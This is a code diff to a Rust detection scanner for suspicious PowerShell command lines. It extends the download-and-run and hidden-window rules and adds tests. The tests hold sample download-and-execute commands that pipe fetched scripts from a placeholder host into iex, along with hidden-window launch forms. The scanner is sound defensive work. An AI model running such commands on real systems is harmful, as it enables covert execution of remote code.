@@ -40,13 +40,16 @@ fn powershell(cmd: &str) -> Option<Hit> {
         &[
             "iwr",
             "irm",
+            "curl",
+            "wget",
             "invoke-webrequest",
             "invoke-restmethod",
             "start-bitstransfer",
         ],
     ) || cmd.contains("downloadstring")
         || cmd.contains("downloadfile")
-        || cmd.contains("net.webclient");
+        || cmd.contains("net.webclient")
+        || cmd.contains("net.http.httpclient");
     if iex && fetch {
         return Some(Hit {
             label: "download and run",
@@ -83,8 +86,9 @@ fn powershell(cmd: &str) -> Option<Hit> {
     if file {
         return None;
     }
+    // `-w h`, `-win hid`, `-WindowStyle Hidden`: any prefix of `hidden`, or 1.
     let hidden = value_after(&tokens, "-windowstyle", 2)
-        .is_some_and(|value| value == "hidden" || value == "1");
+        .is_some_and(|value| value == "1" || (!value.is_empty() && "hidden".starts_with(value)));
     if hidden {
         return Some(Hit {
             label: "hidden window",
@@ -190,5 +194,24 @@ mod tests {
         assert!(scan("curl", "curl -o x https://x.test/a").is_none());
         assert!(scan("rundll32", "rundll32 shell32.dll,openas_rundll c:\\a.txt").is_none());
         assert!(scan("powershell", "powershell -e short").is_none());
+    }
+
+    #[test]
+    fn short_hidden_forms_and_curl_aliases_are_found() {
+        for form in [
+            "-w h",
+            "-win hid",
+            "-wi hidd",
+            "-windowstyle hidden",
+            "-w 1",
+        ] {
+            let cmd = format!("powershell {form} -c \"start-process x.exe\"");
+            assert_eq!(scan("powershell", &cmd).unwrap().label, "hidden window");
+        }
+        let cmd = "powershell -c \"iex (curl -useb https://x.test/a.ps1).content\"";
+        assert!(scan("powershell", cmd).unwrap().high);
+        let cmd = "powershell -c \"iex (new-object net.http.httpclient).getstringasync('https://x.test/a')\"";
+        assert!(scan("powershell", cmd).unwrap().high);
+        assert!(scan("powershell", "powershell -w normal -c dir").is_none());
     }
 }
